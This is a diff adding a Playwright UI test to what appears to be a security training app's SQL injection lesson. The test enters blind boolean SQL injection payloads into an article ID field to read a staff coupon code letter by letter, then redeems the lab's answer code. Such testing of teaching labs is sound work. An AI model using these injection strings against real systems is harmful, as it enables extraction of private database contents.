@@ -58,6 +58,27 @@ class SqlInjectionAdvancedLessonUITest extends PlaywrightTest {
   }
 
   @Test
+  @DisplayName("the stock check answers true or false questions about the staff coupon")
+  void readStaffCouponBlind() {
+    lesson.goToPage(4);
+    Locator stock = lesson.getVisibleLessonPage().locator("#blind-stock-result");
+    lesson.field("article_id").fill("4 AND SUBSTRING((SELECT code FROM staff_coupons),1,1) = 'a'");
+    lesson.button("Check stock").click();
+    assertThat(stock).hasText("This article is not in stock.");
+    lesson.field("article_id").fill("4 AND SUBSTRING((SELECT code FROM staff_coupons),1,1) = 'w'");
+    lesson.button("Check stock").click();
+    assertThat(stock).hasText("This article is in stock.");
+
+    lesson.field("coupon_code").fill("wrong");
+    lesson.button("Redeem").click();
+    assertThat(lesson.feedback()).containsText("not the staff discount code");
+    lesson.assertNotSolved(4);
+    lesson.field("coupon_code").fill("wolfpack7");
+    lesson.button("Redeem").click();
+    lesson.assertSolved(4);
+  }
+
+  @Test
   @DisplayName("the register form tells whether a guessed letter is right")
   void findPasswordOfTom() {
     lesson.goToPage(5);
